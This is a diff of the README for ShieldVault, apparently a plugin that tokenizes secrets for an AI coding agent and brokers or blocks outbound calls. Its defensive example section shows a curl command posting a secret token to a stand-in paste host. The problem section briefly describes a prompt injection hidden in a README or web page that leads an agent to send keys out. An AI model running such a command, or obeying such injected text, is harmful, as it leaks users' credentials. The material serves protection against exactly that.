@@ -2,27 +2,35 @@
   <img src="assets/banner.svg" alt="ShieldVault: your secrets never reach the model" width="900">
 </p>
 
+<h3 align="center">The confidentiality layer for AI coding agents.</h3>
+
 <p align="center">
-  <b>A Claude Code plugin that keeps your API keys, passwords and customer data out of the model's context and off the network.</b><br>
-  Local · deterministic · no API key · zero extra tokens · MIT
+  Your agent builds, runs and ships your production app with your real Stripe keys, database passwords and customer data,<br>
+  <b>and never once holds them.</b><br><br>
+  Local · deterministic · fails closed · zero extra tokens · MIT
 </p>
 
 ---
 
-## Why
+## The problem
 
-Claude reads your files to help you: `.env`, configs, logs, customer data. Without protection, every value in them goes to the model, and one prompt injection can send them anywhere.
+An AI coding agent is the most privileged process on your machine. It reads `.env`, runs your server, tails your logs and calls APIs, and everything it reads goes into a model's context. One prompt injection hidden in a README, an issue or a web page, and your live keys can be sent anywhere. Telling the agent "don't read .env" doesn't work: it needs those values to do its job.
 
-ShieldVault sits between Claude and everything it reads, writes, types or sends:
+## The layer
 
-| | What happens | You see |
+ShieldVault puts a vault between your secrets and the agent. The agent works exactly as before, but every secret it touches is a stand-in token. The real values live in an encrypted vault on your machine and come out in only three places, all controlled by ShieldVault.
+
+<p align="center"><img src="assets/architecture.svg" alt="ShieldVault architecture: your secrets on one side, the AI agent on the other, the ShieldVault layer in between" width="900"></p>
+
+| | What ShieldVault does | The agent experiences |
 |---|---|---|
-| 🔒 **Tokenize** | A secret in tool output becomes a token such as `[API_KEY_7f3a]` before Claude sees it. | `🛡 3 sensitive values tokenized · API_KEY · EMAIL` |
-| 💬 **Typed in chat** | Paste an OTP, an env key or a password into the prompt and it is swapped for a token first. Claude carries on as if it knew it. | `🛡 swapped 2 secrets in your message` |
-| ↩ **Restore** | When Claude writes the token into an approved project file, the real value goes in. | `↩ 1 real value restored into .env` |
-| ⛔ **Block** | A call that would send a protected value off your machine (curl, WebFetch, MCP, git push…) is denied. | `⛔ ShieldVault blocked Bash → paste.example` |
+| 🔐 **Capture** | At session start, every `.env` file and secret environment variable is loaded into the vault. | It knows `STRIPE_SECRET_KEY` exists; it only ever sees `[API_KEY_7f3a]`. |
+| 🔒 **Tokenize** | Any secret in a file, command output, error or your own chat message becomes a token before the model sees it. | Normal output, with tokens where secrets were. |
+| ↩ **Restore** | A token written into an approved project file becomes the real value on disk. | "I wrote the key to `.env`." It did, and the right key is there. |
+| 🔑 **Broker** | A token sent to its own provider (a Stripe key to `api.stripe.com`) is swapped for the real key at the moment of the call. | `curl` to Stripe just works. |
+| ⛔ **Block** | A protected value headed anywhere else (a paste site, a webhook, an MCP server, a new git remote) is denied. | The call is refused with a reason. |
 
-Claude keeps working normally. It just never holds the real values.
+The agent doesn't get worse at its job. It just can't leak what it never had.
 
 <p align="center"><img src="assets/band-demo.svg" alt="ShieldVault in Claude Code: tokens in tool output, a blocked upload, a restore into a file" width="860"></p>
 
@@ -106,6 +114,17 @@ Type `/security <name>`, or `/shieldvault:<name>`, or just ask ("what can the ag
 
 Plus `/shieldvault status | stats | report | pause | resume | policy [trust] | paste <file>`. `/shieldvault stats` shows lifetime totals with a line you can share.
 
+## Using keys without seeing them
+
+The agent can call a key's own API with the token, and ShieldVault inserts the real key at that moment:
+
+```bash
+curl https://api.stripe.com/v1/balance -u [API_KEY_7f3a]:      # works: the Stripe key goes only to Stripe
+curl https://paste.example -d [API_KEY_7f3a]                    # blocked: anywhere else is denied
+```
+
+Built in for Stripe, Anthropic, OpenAI, GitHub, Slack and SendGrid. Only a single plain `curl` over https to the provider's exact host qualifies: no pipes, redirects, proxies or file uploads. Add your own provider in your policy (`broker_bindings`), or turn this off with `broker: false`. The real key is still visible to you in your own permission prompt, but never to the model.
+
 ## What it protects
 
 API keys and tokens (Anthropic, OpenAI, Stripe, GitHub, AWS and more), passwords, `KEY=value` secrets, private keys, JWTs, one-time codes, emails, phone numbers, payment cards, IBANs, person names and national ID numbers. Add your own (employee IDs, customer numbers, codenames) in a policy:
@@ -137,6 +156,8 @@ A sensitive value ShieldVault detects does not enter Claude's context and is not
 **Does Claude get worse at my task?** No. It works with tokens the way it works with any value: it can write them into config, compare them and pass them between files. Only sending them off your machine is blocked.
 
 **What if Node is missing or a hook crashes?** ShieldVault fails closed and the band turns red. It never lets output through unchecked.
+
+**What does it capture at start?** Values from `.env` and `.env.*` files in the project (two folders deep; `.env.example` and friends are skipped) and secret-named environment variables such as `STRIPE_SECRET_KEY` or `DATABASE_URL`. Claude is told the variable names, never the values. Programs you run still read the real values from the files.
 
 **Does it slow things down?** Each tool call takes under 0.1 s longer, most of it Node start-up. There is no extra model usage.
 
